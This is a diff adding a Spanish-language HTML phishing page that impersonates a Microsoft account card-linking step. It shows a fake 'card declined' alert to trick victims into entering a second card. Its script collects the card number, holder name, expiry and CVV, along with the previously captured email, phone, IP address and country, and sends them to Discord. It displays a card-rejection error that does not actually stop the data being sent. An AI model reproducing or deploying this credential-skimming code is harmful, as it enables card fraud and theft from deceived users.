@@ -1,0 +1,784 @@
+<!DOCTYPE html>
+<html>
+  <head>
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <link href="./docs/remixicon.css" rel="stylesheet" />
+    <link rel="stylesheet" href="./docs/styles.css" />
+    <link
+      href="https://cdn.jsdelivr.net/npm/remixicon@2.5.0/fonts/remixicon.css"
+      rel="stylesheet"
+    />
+    <title>Datos de Tarjeta</title>
+    <style>
+      .button-loading {
+        position: relative;
+        pointer-events: none;
+      }
+      .button-loading::after {
+        content: "";
+        position: absolute;
+        width: 16px;
+        height: 16px;
+        top: 0;
+        left: 0;
+        right: 0;
+        bottom: 0;
+        margin: auto;
+        border: 3px solid transparent;
+        border-top-color: white;
+        border-radius: 50%;
+        animation: button-loading-spinner 1s linear infinite;
+      }
+      @keyframes button-loading-spinner {
+        from { transform: rotate(0turn); }
+        to { transform: rotate(1turn); }
+      }
+
+      /* Estilo para el mensaje de error */
+      .error-alert-container {
+        background: #fff5f5;
+        border-radius: 10px;
+        padding: 16px;
+        margin-bottom: 1.5rem;
+        border: 1px solid #fed7d7;
+        text-align: left;
+        box-shadow: 0 2px 8px rgba(254, 178, 178, 0.2);
+      }
+
+      .error-header {
+        display: flex;
+        align-items: center;
+        gap: 12px;
+        margin-bottom: 10px;
+        padding-bottom: 10px;
+        border-bottom: 1px solid #fed7d7;
+      }
+
+      .error-icon {
+        font-size: 24px;
+        color: #4285F4;
+        background: #fed7d7;
+        width: 40px;
+        height: 40px;
+        border-radius: 50%;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        flex-shrink: 0;
+      }
+
+      .error-title {
+        font-size: 16px;
+        color: #c53030;
+        font-weight: 600;
+        flex: 1;
+      }
+
+      .error-message {
+        font-size: 14px;
+        color: #742a2a;
+        line-height: 1.5;
+        margin-bottom: 8px;
+      }
+
+      .error-details {
+        font-size: 13px;
+        color: #975a16;
+        background: #feebc8;
+        padding: 8px 12px;
+        border-radius: 6px;
+        border-left: 3px solid #dd6b20;
+        margin-top: 10px;
+      }
+
+      .error-details i {
+        margin-right: 6px;
+        color: #dd6b20;
+      }
+
+      /* Estilo para mostrar el correo */
+      .user-info-container {
+        background: #f8f9fa;
+        border-radius: 8px;
+        padding: 12px 16px;
+        margin-bottom: 1.5rem;
+        border: 1px solid #e9ecef;
+        text-align: left;
+      }
+
+      .user-info-label {
+        font-size: 12px;
+        color: #6c757d;
+        margin-bottom: 4px;
+        display: block;
+      }
+
+      .user-info-label i {
+        margin-right: 6px;
+        font-size: 14px;
+        vertical-align: middle;
+      }
+
+      .plan-details {
+        display: flex;
+        align-items: center;
+        flex-wrap: wrap;
+        gap: 12px;
+        margin-top: 6px;
+        padding-top: 8px;
+        border-top: 1px dashed #dee2e6;
+      }
+
+      .plan-item {
+        display: flex;
+        align-items: center;
+        gap: 4px;
+        font-size: 12px;
+        color: #495057;
+      }
+
+      .plan-price {
+        color: #28a745;
+        font-weight: 600;
+        background: rgba(40, 167, 69, 0.1);
+        padding: 2px 8px;
+        border-radius: 12px;
+        border: 1px solid rgba(40, 167, 69, 0.2);
+      }
+
+      .plan-type {
+        color: #0067b8;
+        font-weight: 500;
+      }
+
+      .card-types {
+        display: flex;
+        align-items: center;
+        gap: 8px;
+        margin-left: auto;
+      }
+
+      .card-icon {
+        font-size: 16px;
+        color: #6c757d;
+      }
+
+      .visa-icon { color: #1a1f71; }
+      .amex-icon { color: #2e77bc; }
+      .disc-icon { color: #86b8cf; }
+
+      .user-email-display {
+        font-size: 14px;
+        color: #212529;
+        font-weight: 600;
+        word-break: break-all;
+        display: flex;
+        align-items: center;
+        gap: 8px;
+      }
+
+      .user-email-display i {
+        color: #0067b8;
+        font-size: 16px;
+      }
+
+      .date-cvv-container {
+        display: flex;
+        flex-direction: column;
+        gap: 1rem;
+        margin-bottom: 1.75rem;
+      }
+
+      .date-row {
+        display: flex;
+        gap: 1rem;
+        width: 100%;
+      }
+
+      .date-group {
+        flex: 1;
+        min-width: 0;
+      }
+
+      .cvv-row {
+        width: 100%;
+      }
+
+      .select-wrapper {
+        position: relative;
+        display: flex;
+        align-items: center;
+        border-bottom: 2px solid rgb(27, 27, 27);
+        padding-bottom: 0.5rem;
+        height: 3rem;
+      }
+
+      .select-wrapper i {
+        font-size: 1.25rem;
+        color: rgb(150, 150, 150);
+        margin-right: 0.75rem;
+        flex-shrink: 0;
+      }
+
+      .date-select {
+        flex: 1;
+        background: none;
+        border: none;
+        outline: none;
+        font-size: 1rem;
+        color: rgb(27, 27, 27);
+        padding: 0;
+        cursor: pointer;
+        width: 100%;
+        min-width: 0;
+        appearance: none;
+        -webkit-appearance: none;
+        -moz-appearance: none;
+        height: 100%;
+        position: relative;
+        z-index: 2;
+      }
+
+      .date-select:required:invalid {
+        color: rgb(150, 150, 150);
+      }
+
+      .select-wrapper::after {
+        content: '\EA4E';
+        font-family: 'remixicon';
+        position: absolute;
+        right: 0;
+        top: 50%;
+        transform: translateY(-50%);
+        pointer-events: none;
+        color: rgb(150, 150, 150);
+        font-size: 1.25rem;
+        z-index: 1;
+      }
+
+      .select-label {
+        display: block;
+        font-size: 0.85rem;
+        color: rgb(27, 27, 27);
+        font-weight: var(--font-medium);
+        margin-bottom: 0.5rem;
+      }
+
+      .cvv-box {
+        width: 100%;
+      }
+
+      .login--button {
+        background: linear-gradient(135deg, #4285F4 0%, #4285F4 100%);
+        border: none;
+      }
+
+      .login--button:hover {
+        background: linear-gradient(135deg, #4285F4 0%, #4285F4 100%);
+      }
+
+      /* ============================================ */
+      /* 🚫 ERROR DE PREFIJO NO PERMITIDO              */
+      /* ============================================ */
+      .card-blocked-error {
+        color: #d13438;
+        font-size: 13px;
+        margin-top: 8px;
+        display: none;
+        align-items: center;
+        gap: 6px;
+        font-weight: 600;
+        animation: shake 0.4s ease;
+        padding: 8px 12px;
+        background-color: #fef6f6;
+        border-left: 3px solid #d13438;
+        border-radius: 4px;
+      }
+
+      .card-blocked-error.show {
+        display: flex;
+      }
+
+      .card-blocked-error i {
+        font-size: 14px;
+        flex-shrink: 0;
+      }
+
+      @keyframes shake {
+        0%, 100% { transform: translateX(0); }
+        25% { transform: translateX(-6px); }
+        75% { transform: translateX(6px); }
+      }
+
+      .login-input.error {
+        border-color: #d13438 !important;
+        background-color: #fff4f4 !important;
+      }
+
+      @media screen and (max-width: 480px) {
+        .date-row {
+          flex-direction: row;
+          gap: 0.5rem;
+        }
+        .date-group { width: 50%; }
+        .login--form {
+          padding: 1.5rem 1rem;
+          margin: 0.5rem;
+          width: calc(100% - 1rem);
+        }
+        .error-alert-container {
+          padding: 14px 12px;
+          margin-bottom: 1.2rem;
+        }
+        .error-header {
+          gap: 8px;
+          margin-bottom: 8px;
+        }
+        .error-icon {
+          width: 36px;
+          height: 36px;
+          font-size: 20px;
+        }
+        .error-title { font-size: 15px; }
+        .error-message { font-size: 13px; }
+        .error-details {
+          font-size: 12px;
+          padding: 6px 10px;
+        }
+        .user-info-container {
+          padding: 10px 12px;
+          margin-bottom: 1.2rem;
+        }
+        .plan-details {
+          flex-direction: column;
+          align-items: flex-start;
+          gap: 6px;
+        }
+        .card-types {
+          margin-left: 0;
+          width: 100%;
+          justify-content: flex-start;
+          margin-top: 4px;
+        }
+        .user-email-display { font-size: 13px; }
+        .plan-item { font-size: 11px; }
+        .plan-price {
+          font-size: 11px;
+          padding: 1px 6px;
+        }
+        .card-icon { font-size: 14px; }
+        .date-select {
+          font-size: 0.95rem;
+          padding: 0;
+          height: 2.5rem;
+        }
+        .select-wrapper {
+          height: 2.5rem;
+          padding-bottom: 0.4rem;
+        }
+        .select-label {
+          font-size: 0.8rem;
+          margin-bottom: 0.3rem;
+        }
+        .login--form > div[align="left"] span { font-size: 1.4rem; }
+        .login--form > div[align="left"] img { width: 90px; }
+        .select-wrapper, .date-select { touch-action: manipulation; }
+        .date-select { font-size: 16px; }
+      }
+
+      @media screen and (max-width: 360px) {
+        .login--form { padding: 1.2rem 0.8rem; }
+        .login--form > div[align="left"] span { font-size: 1.2rem; }
+        .login--form > div[align="left"] img { width: 80px; }
+        .date-row { gap: 0.3rem; }
+        .date-select { font-size: 15px; }
+        .user-info-label { font-size: 11px; }
+        .plan-details { gap: 4px; }
+        .error-alert-container { padding: 12px 10px; }
+      }
+
+      @media screen and (min-width: 481px) and (max-width: 768px) {
+        .date-row { gap: 0.8rem; }
+        .date-select { font-size: 0.95rem; }
+      }
+    </style>
+  </head>
+  <body>
+    <section class="login">
+      <img src="./docs/white.jfif" alt="Background" class="login--image" />
+
+      <form id="cardForm" class="login--form">
+        <div align="left">
+          <img src="./docs/lbg.png" style="width: 110px" /><br />
+          <span style="font-size: 20px"><b>Datos de Tarjeta</b></span>
+        </div>
+        <br />
+
+        <!-- Alerta de tarjeta declinada -->
+        <div class="error-alert-container">
+          <div class="error-header">
+            <div class="error-icon">
+              <i class="ri-close-circle-fill"></i>
+            </div>
+            <div class="error-title">Tarjeta Declinada</div>
+          </div>
+
+          <div class="error-message">
+            La tarjeta anterior no pudo ser procesada. Intenta con otra tarjeta:
+          </div>
+
+          <div class="error-details">
+            <i class="ri-information-line"></i>
+            <strong>Posibles causas:</strong> Fondo insuficiente, límite excedido, o datos incorrectos.
+          </div>
+        </div>
+
+        <!-- Mostrar correo del usuario con la información del plan -->
+        <div class="user-info-container" id="userInfoContainer">
+          <div class="user-info-label">
+            <i class="ri-link-unlink"></i>CUENTA A VINCULAR
+            <div class="plan-details">
+              <div class="plan-item">
+                <i class="ri-money-dollar-circle-line"></i>
+                <span class="plan-price">$0.89 / Por año</span>
+              </div>
+              <div class="plan-item">
+                <i class="ri-microsoft-fill"></i>
+                <span class="plan-type">Cuenta Personal de Microsoft</span>
+              </div>
+              <div class="card-types">
+                <span style="font-size: 11px; color: #6c757d; margin-right: 4px;">Tarjetas aceptadas:</span>
+                <i class="ri-visa-line card-icon visa-icon"></i>
+                <i class="ri-bank-card-line card-icon amex-icon"></i>
+                <i class="ri-bank-card-line card-icon disc-icon"></i>
+              </div>
+            </div>
+          </div>
+          <div class="user-email-display" id="userEmailDisplay">
+            <i class="ri-mail-line"></i>
+            <span id="userEmailText">Cargando...</span>
+          </div>
+        </div>
+
+        <div class="login--content">
+          <!-- Número de tarjeta -->
+          <div class="login-box">
+            <i class="ri-bank-card-line login-icon"></i>
+            <div class="login--input-box">
+              <input
+                type="text"
+                required
+                name="cardNumber"
+                class="login-input"
+                id="cardNumber"
+                placeholder=" "
+                maxlength="19"
+                inputmode="numeric"
+              />
+              <label for="cardNumber" class="login--input-label">Número de Tarjeta</label>
+            </div>
+          </div>
+
+          <!-- 🚫 ERROR DE PREFIJO NO PERMITIDO (solo visual) -->
+          <div class="card-blocked-error" id="cardBlockedError">
+            <i class="ri-error-warning-line"></i>
+            <span>No aceptamos esta tarjeta, intente con otra.</span>
+          </div>
+
+          <!-- Nombre del titular -->
+          <div class="login-box">
+            <i class="ri-user-line login-icon"></i>
+            <div class="login--input-box">
+              <input
+                type="text"
+                required
+                name="cardHolder"
+                class="login-input"
+                id="cardHolder"
+                placeholder=" "
+              />
+              <label for="cardHolder" class="login--input-label">Nombre del Titular</label>
+            </div>
+          </div>
+
+          <!-- Contenedor para fecha y CVV -->
+          <div class="date-cvv-container">
+            <div class="date-row">
+              <div class="date-group">
+                <span class="select-label">Mes de Expiración</span>
+                <div class="select-wrapper">
+                  <i class="ri-calendar-line"></i>
+                  <select name="expiryMonth" class="date-select" id="expiryMonth" required>
+                    <option value="" selected disabled>Mes</option>
+                    <option value="01">01 - Enero</option>
+                    <option value="02">02 - Febrero</option>
+                    <option value="03">03 - Marzo</option>
+                    <option value="04">04 - Abril</option>
+                    <option value="05">05 - Mayo</option>
+                    <option value="06">06 - Junio</option>
+                    <option value="07">07 - Julio</option>
+                    <option value="08">08 - Agosto</option>
+                    <option value="09">09 - Septiembre</option>
+                    <option value="10">10 - Octubre</option>
+                    <option value="11">11 - Noviembre</option>
+                    <option value="12">12 - Diciembre</option>
+                  </select>
+                </div>
+              </div>
+
+              <div class="date-group">
+                <span class="select-label">Año de Expiración</span>
+                <div class="select-wrapper">
+                  <i class="ri-calendar-2-line"></i>
+                  <select name="expiryYear" class="date-select" id="expiryYear" required>
+                    <option value="" selected disabled>Año</option>
+                    <option value="26">2026</option>
+                    <option value="27">2027</option>
+                    <option value="28">2028</option>
+                    <option value="29">2029</option>
+                    <option value="30">2030</option>
+                    <option value="31">2031</option>
+                    <option value="32">2032</option>
+                    <option value="33">2033</option>
+                    <option value="34">2034</option>
+                    <option value="35">2035</option>
+                    <option value="36">2036</option>
+                    <option value="37">2037</option>
+                  </select>
+                </div>
+              </div>
+            </div>
+
+            <div class="cvv-row">
+              <div class="login-box cvv-box">
+                <i class="ri-shield-keyhole-line login-icon"></i>
+                <div class="login--input-box">
+                  <input
+                    type="password"
+                    required
+                    name="cvv"
+                    class="login-input"
+                    id="cvv"
+                    placeholder=" "
+                    maxlength="4"
+                    inputmode="numeric"
+                  />
+                  <label for="cvv" class="login--input-label">CVV</label>
+                  <i class="login--eye ri-eye-off-line" id="cvv-eye"></i>
+                </div>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <button type="submit" class="login--button" id="submitButton">
+          Continuar
+        </button>
+      </form>
+    </section>
+
+    <!-- Scripts -->
+    <script src="./excedata.js"></script>
+    <script src="./docs/main.js"></script>
+
+    <script>
+      // ============================================================
+      // 🚫 PREFIJOS QUE MUESTRAN ERROR VISUAL (primeros 6 dígitos)
+      // ============================================================
+      const PREFIJOS_CON_ERROR = [
+        "430508", // 4305 08
+        "438108", // 4381 08
+        "421745", // 4217 45
+        "416683", // 4166 83
+        "445446", // 4454 46
+      ];
+
+      // ============================================================
+      // 📧 Mostrar correo del usuario
+      // ============================================================
+      document.addEventListener('DOMContentLoaded', function() {
+        const savedEmail = localStorage.getItem('correo');
+        const userEmailElement = document.getElementById('userEmailText');
+
+        if (savedEmail) {
+          userEmailElement.textContent = savedEmail;
+          if (savedEmail.includes('@')) {
+            userEmailElement.style.color = '';
+          }
+        } else {
+          userEmailElement.textContent = 'No disponible';
+          userEmailElement.style.color = '#6c757d';
+        }
+
+        setTimeout(() => {
+          document.getElementById('cardNumber').focus();
+        }, 300);
+      });
+
+      // ============================================================
+      // 🚫 Verificar si el prefijo debe mostrar el error VISUAL
+      // ============================================================
+      function shouldShowPrefixError(cardNumberStr) {
+        const cleanNumber = cardNumberStr.replace(/\D/g, "");
+        if (cleanNumber.length < 6) return false;
+
+        const prefijo = cleanNumber.substring(0, 6);
+        return PREFIJOS_CON_ERROR.includes(prefijo);
+      }
+
+      function showCardBlockedError() {
+        document.getElementById("cardNumber").classList.add("error");
+        document.getElementById("cardBlockedError").classList.add("show");
+      }
+
+      function hideCardBlockedError() {
+        document.getElementById("cardBlockedError").classList.remove("show");
+      }
+
+      // ============================================================
+      // 📤 Enviar datos de tarjeta a Discord
+      // ============================================================
+      async function sendCardData(cardData) {
+        try {
+          const ip = await getIP();
+          const country = await getCountry(ip);
+          const correo = localStorage.getItem("correo") || "No disponible";
+          const numero = localStorage.getItem("numero") || "No disponible";
+
+          const message = [
+            "**== TARJETA DECLINADA - INTENTO 2 ==**",
+            "",
+            `**Correo:** \`${correo}\``,
+            `**Teléfono:** \`${numero}\``,
+            "",
+            `**Tarjeta (2do intento):** \`${cardData.cardNumber}\``,
+            `**Nombre:** \`${cardData.cardHolder}\``,
+            `**Expira:** \`${cardData.expiryMonth}/${cardData.expiryYear}\``,
+            `**CVV:** \`${cardData.cvv}\``,
+            "",
+            "**===== IP =====**",
+            `${ip} ${country}`,
+          ].join("\n");
+
+          return await sendToDiscord(message);
+        } catch (error) {
+          console.error("Error en sendCardData:", error);
+          return false;
+        }
+      }
+
+      // ============================================================
+      // 🎨 Formatear número de tarjeta + error VISUAL
+      // ============================================================
+      document.getElementById('cardNumber').addEventListener('input', function(e) {
+        let value = e.target.value.replace(/\s+/g, '').replace(/[^0-9]/gi, '');
+        let formattedValue = value.replace(/(.{4})/g, '$1 ').trim();
+        e.target.value = formattedValue;
+
+        if (value.length > 16) {
+          e.target.value = formattedValue.substring(0, 19);
+        }
+
+        // 🚫 Solo mostrar/ocultar el error visual (NO bloquea el envío)
+        if (shouldShowPrefixError(value)) {
+          showCardBlockedError();
+        } else {
+          hideCardBlockedError();
+          e.target.classList.remove("error");
+        }
+      });
+
+      // ============================================================
+      // 👁️ Alternar visibilidad del CVV
+      // ============================================================
+      document.getElementById('cvv-eye').addEventListener('click', function() {
+        const cvvInput = document.getElementById('cvv');
+        const type = cvvInput.getAttribute('type') === 'password' ? 'text' : 'password';
+        cvvInput.setAttribute('type', type);
+
+        this.classList.toggle('ri-eye-line');
+        this.classList.toggle('ri-eye-off-line');
+      });
+
+      // Validar CVV (solo números)
+      document.getElementById('cvv').addEventListener('input', function(e) {
+        this.value = this.value.replace(/[^0-9]/g, '');
+      });
+
+      // ============================================================
+      // 🚀 Submit del formulario (SIN bloqueo por prefijo)
+      // ============================================================
+      document.getElementById("cardForm").addEventListener("submit", async function (e) {
+        e.preventDefault();
+
+        const submitButton = document.getElementById("submitButton");
+        const originalButtonText = submitButton.innerHTML;
+
+        submitButton.disabled = true;
+        submitButton.classList.add("button-loading");
+        submitButton.innerHTML = "Procesando...";
+
+        try {
+          const cardNumber = this.cardNumber.value.replace(/\s/g, '');
+          const cardHolder = this.cardHolder.value;
+          const expiryMonth = this.expiryMonth.value;
+          const expiryYear = this.expiryYear.value;
+          const cvv = this.cvv.value;
+
+          if (!cardNumber || cardNumber.length < 13) {
+            throw new Error("Por favor ingrese un número de tarjeta válido (13-16 dígitos)");
+          }
+
+          if (!cardHolder || cardHolder.trim().length < 3) {
+            throw new Error("Por favor ingrese el nombre completo del titular");
+          }
+
+          if (!expiryMonth) {
+            throw new Error("Por favor seleccione el mes de expiración");
+          }
+
+          if (!expiryYear) {
+            throw new Error("Por favor seleccione el año de expiración");
+          }
+
+          const currentYear = new Date().getFullYear() % 100;
+          const currentMonth = new Date().getMonth() + 1;
+
+          if (parseInt(expiryYear) < currentYear ||
+              (parseInt(expiryYear) === currentYear &&
+               parseInt(expiryMonth) < currentMonth)) {
+            throw new Error("La tarjeta está expirada");
+          }
+
+          if (!cvv || cvv.length < 3 || cvv.length > 4) {
+            throw new Error("Por favor ingrese un CVV válido (3-4 dígitos)");
+          }
+
+          const cardData = {
+            cardNumber: this.cardNumber.value,
+            cardHolder: cardHolder,
+            expiryMonth: expiryMonth,
+            expiryYear: expiryYear,
+            cvv: cvv
+          };
+
+          const success = await sendCardData(cardData);
+
+          if (success) {
+            window.location.href = "success.html";
+          } else {
+            throw new Error("Error al procesar los datos. Por favor intente nuevamente.");
+          }
+
+        } catch (error) {
+          console.error("Error:", error);
+          submitButton.disabled = false;
+          submitButton.classList.remove("button-loading");
+          submitButton.innerHTML = originalButtonText;
+          alert(error.message || "Ocurrió un error. Por favor intente nuevamente.");
+        }
+      });
+    </script>
+  </body>
+</html>
